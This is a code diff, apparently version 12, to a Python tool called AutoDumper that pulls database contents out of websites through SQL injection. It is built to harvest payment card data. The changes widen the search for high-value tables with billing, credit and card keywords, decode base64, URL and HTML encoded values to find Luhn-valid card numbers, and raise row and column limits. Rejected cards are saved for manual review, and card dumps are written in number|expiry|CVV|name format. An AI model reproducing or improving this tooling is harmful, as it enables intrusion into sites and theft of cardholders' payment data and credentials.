@@ -26,6 +26,7 @@ import json
 import csv
 import html
 import time
+import base64
 import asyncio
 import aiohttp
 import hashlib
@@ -76,6 +77,9 @@ class ParsedDumpData:
     # Combo lists
     combos_user_pass: List[str] = field(default_factory=list)
     combos_email_pass: List[str] = field(default_factory=list)
+    
+    # v12: Quarantined cards (rejected by is_real_card but Luhn-valid)
+    cards_quarantined: List[Dict] = field(default_factory=list)
     
     # Files generated
     files: Dict[str, str] = field(default_factory=dict)
@@ -534,13 +538,32 @@ def categorize_row(row: Dict[str, str]) -> Dict[str, list]:
             except (json.JSONDecodeError, TypeError, ValueError):
                 pass
         # Also try PHP serialized: s:3:"pan";s:16:"4111111111111111";
+        # v12: Enhanced parser handles nested arrays, integer values, booleans
         if val_str and val_str[:2] in ('a:', 's:', 'O:'):
             try:
-                _php_pairs = re.findall(
+                # String key → string value pairs
+                _php_str_pairs = re.findall(
                     r's:\d+:"([^"]+)";s:\d+:"([^"]+)"', val_str
                 )
-                for _pk, _pv in _php_pairs:
+                for _pk, _pv in _php_str_pairs:
                     _extra_cols[f"{col}.{_pk}"] = _pv
+                # String key → integer value pairs (i:NNN;)
+                _php_int_pairs = re.findall(
+                    r's:\d+:"([^"]+)";i:(\d+);', val_str
+                )
+                for _pk, _pv in _php_int_pairs:
+                    _extra_cols[f"{col}.{_pk}"] = _pv
+                # String key → boolean value pairs (b:0; or b:1;)
+                _php_bool_pairs = re.findall(
+                    r's:\d+:"([^"]+)";b:([01]);', val_str
+                )
+                for _pk, _pv in _php_bool_pairs:
+                    _extra_cols[f"{col}.{_pk}"] = _pv
+                # Nested arrays: a:N:{...} — extract all string values
+                # that look like card numbers directly
+                for _nested_num in re.findall(r's:\d+:"(\d{13,19})"', val_str):
+                    if _luhn_check(_nested_num):
+                        _extra_cols[f"{col}._nested_card"] = _nested_num
             except Exception:
                 pass
     if _extra_cols:
@@ -618,12 +641,25 @@ def categorize_row(row: Dict[str, str]) -> Dict[str, list]:
 
         # Card numbers — Luhn-checkable 13-19 digit strings
         # v11: Also strip dots as separator (some systems store 4111.1111.1111.1111)
-        clean_val = re.sub(r'[\s\-.]+', '', val_str)
-        if _VAL_CARD_NUM.match(clean_val) and _luhn_check(clean_val):
-            card_entry[col] = val_str
-        # Masked PAN (indicates card storage — DB likely has full PANs)
-        elif _VAL_MASKED_PAN.match(val_str):
-            card_entry[col] = val_str
+        # v12: Split multi-value cells (comma/semicolon/pipe/newline separated)
+        _card_found_in_cell = False
+        _cell_segments = re.split(r'[,;\|\n\r\t]+', val_str) if any(d in val_str for d in (',', ';', '|', '\n', '\t')) else [val_str]
+        for _seg in _cell_segments:
+            _seg = _seg.strip()
+            if not _seg:
+                continue
+            clean_seg = re.sub(r'[\s\-.]+', '', _seg)
+            if _VAL_CARD_NUM.match(clean_seg) and _luhn_check(clean_seg):
+                card_entry[col] = _seg
+                _card_found_in_cell = True
+                break
+        if not _card_found_in_cell:
+            clean_val = re.sub(r'[\s\-.]+', '', val_str)
+            if _VAL_CARD_NUM.match(clean_val) and _luhn_check(clean_val):
+                card_entry[col] = val_str
+            # Masked PAN (indicates card storage — DB likely has full PANs)
+            elif _VAL_MASKED_PAN.match(val_str):
+                card_entry[col] = val_str
 
         # Track data detection (magnetic stripe / EMV)
         for track_pat, track_type in ALL_TRACK_PATTERNS:
@@ -1157,6 +1193,7 @@ class AutoDumper:
             try:
                 from advanced_techniques import bin_lookup_api, is_real_card
                 verified_cards = []
+                quarantined_cards = []  # v12: Keep rejected cards for review
                 for card_entry in parsed.cards:
                     # Find card number in the entry
                     card_num = ""
@@ -1169,6 +1206,8 @@ class AutoDumper:
                         is_valid, network, reason = is_real_card(card_num)
                         if not is_valid:
                             logger.debug(f"[BIN] Rejected card {card_num[:6]}...: {reason}")
+                            card_entry["_reject_reason"] = reason
+                            quarantined_cards.append(card_entry)
                             continue
                         card_entry["_network"] = network
                         # Try API BIN lookup (rate-limited to avoid abuse)
@@ -1187,8 +1226,11 @@ class AutoDumper:
                 rejected = len(parsed.cards) - len(verified_cards)
                 if rejected > 0:
                     logger.info(f"[BIN] Verified {len(verified_cards)} cards, "
-                               f"rejected {rejected} (test/invalid)")
+                               f"rejected {rejected} (test/invalid), quarantined {len(quarantined_cards)}")
                 parsed.cards = verified_cards
+                # v12: Store quarantined cards for potential manual review
+                if quarantined_cards:
+                    parsed.cards_quarantined = quarantined_cards
             except ImportError:
                 pass
             except Exception as e:
@@ -1917,19 +1959,46 @@ class AutoDumper:
                             'column': col,
                             'source': 'deep_parse',
                         })
+                        # v12: Flag table for priority deeper extraction
+                        if not hasattr(self, '_masked_pan_tables'):
+                            self._masked_pan_tables = set()
+                        self._masked_pan_tables.add(table_name)
 
                     # Credit card scan — check every cell value against card patterns
-                    for cc_pattern, cc_network in ALL_CC_PATTERNS:
-                        for cc_match in cc_pattern.finditer(val_str):
-                            cc_raw = cc_match.group()
-                            if _luhn_check(cc_raw):
-                                parsed.cards.append({
-                                    'number': cc_raw,
-                                    'network': cc_network,
-                                    'table': table_name,
-                                    'column': col,
-                                    'source': 'deep_parse',
-                                })
+                    # v12: Decode base64/URL/HTML variants before scanning
+                    from urllib.parse import unquote as _url_unquote
+                    _scan_variants = [val_str]
+                    _html_dec = html.unescape(val_str)
+                    if _html_dec != val_str:
+                        _scan_variants.append(_html_dec)
+                    _url_dec = _url_unquote(val_str)
+                    if _url_dec != val_str:
+                        _scan_variants.append(_url_dec)
+                    # Base64 decode if it looks valid (16+ alphanum, optional padding)
+                    if len(val_str) >= 16 and re.match(r'^[A-Za-z0-9+/]{16,}={0,2}$', val_str):
+                        try:
+                            _b64_dec = base64.b64decode(val_str).decode('utf-8', errors='ignore')
+                            if _b64_dec and any(c.isdigit() for c in _b64_dec):
+                                _scan_variants.append(_b64_dec)
+                        except Exception:
+                            pass
+                    _seen_cc_nums: set = set()
+                    for _sv in _scan_variants:
+                        for cc_pattern, cc_network in ALL_CC_PATTERNS:
+                            for cc_match in cc_pattern.finditer(_sv):
+                                cc_raw = cc_match.group()
+                                _cc_clean = re.sub(r'[\s\-]', '', cc_raw)
+                                if _cc_clean in _seen_cc_nums:
+                                    continue
+                                if _luhn_check(cc_raw):
+                                    _seen_cc_nums.add(_cc_clean)
+                                    parsed.cards.append({
+                                        'number': cc_raw,
+                                        'network': cc_network,
+                                        'table': table_name,
+                                        'column': col,
+                                        'source': 'deep_parse' if _sv == val_str else 'deep_parse_decoded',
+                                    })
 
                     # v5.0: Track data / magnetic stripe scan
                     # v9.5: Extract PAN from track data and validate with Luhn
@@ -2165,13 +2234,19 @@ class AutoDumper:
                             dump_data.tables[table_name] = columns
                         
                         # Now try to extract data from high-value tables
+                        # v12: Sort by card relevance, raise cap 5→8, add card keywords
                         hv_tables = [t for t in dump_data.tables
                                     if any(kw in t.lower() for kw in
                                           ('user', 'admin', 'account', 'customer', 'member',
                                            'login', 'auth', 'card', 'payment', 'order',
-                                           'credential', 'password', 'secret', 'token', 'session'))]
+                                           'credential', 'password', 'secret', 'token', 'session',
+                                           'billing', 'transaction', 'checkout', 'cc', 'credit'))]
+                        hv_tables.sort(
+                            key=lambda t: score_card_relevance(t, dump_data.tables.get(t, [])),
+                            reverse=True,
+                        )
                         
-                        for table in hv_tables[:5]:
+                        for table in hv_tables[:8]:
                             cols = dump_data.tables[table]
                             # Try data extraction DIOS
                             data_rows = await self._dios_extract_data(
@@ -2422,6 +2497,19 @@ class AutoDumper:
                     country = card.get("_country", card.get("country", ""))
                     f.write(f"{num}|{exp}|{cvv}|{name}|{ctype}|{bank}|{country}\n")
             generated["cards_txt"] = cards_txt_path
+        
+        # Quarantined cards (failed BIN validation but may be valid)
+        if hasattr(parsed, 'cards_quarantined') and parsed.cards_quarantined:
+            quarantine_path = f"{base}_cards_quarantined.json"
+            with open(quarantine_path, 'w') as f:
+                json.dump({
+                    "url": url, "source": parsed.source,
+                    "timestamp": datetime.now().isoformat(),
+                    "note": "Cards that failed BIN validation — review manually",
+                    "count": len(parsed.cards_quarantined),
+                    "cards": parsed.cards_quarantined
+                }, f, indent=2)
+            generated["cards_quarantined"] = quarantine_path
         
         # Credentials JSON
         if parsed.credentials:
@@ -2749,6 +2837,13 @@ class AutoDumper:
             if any(kw in table_lower for kw in INTERESTING_KEYWORDS):
                 extra_tables.append(table)
         
+        # v12: Also include tables flagged by masked PAN detection
+        _mpan_tables = getattr(self, '_masked_pan_tables', set())
+        for table in _mpan_tables - dumped_tables:
+            if table not in extra_tables and table in all_tables:
+                extra_tables.append(table)
+                logger.info(f"[AutoDump] Adding masked-PAN table '{table}' to deeper pass")
+        
         if not extra_tables:
             return
         
@@ -2766,9 +2861,18 @@ class AutoDumper:
                 if not cols:
                     continue
                 
+                # v12: Prioritize card/sensitive columns instead of blind [:10]
+                # and use adaptive row limits based on card relevance
+                _relevance = score_card_relevance(table, cols)
+                if hasattr(self.dumper, '_prioritize_columns'):
+                    _p_cols = self.dumper._prioritize_columns(cols, cap=20)
+                else:
+                    _p_cols = cols[:20]
+                _row_limit = 300 if _relevance >= 30 else 200 if _relevance >= 10 else 100
+                
                 # Use existing dumper to extract rows from this table
                 rows = await self.dumper.extract_data(
-                    sqli_result, table, cols[:10], session, limit=100,
+                    sqli_result, table, _p_cols, session, limit=_row_limit,
                 )
                 if rows:
                     initial_dump.data[table] = rows
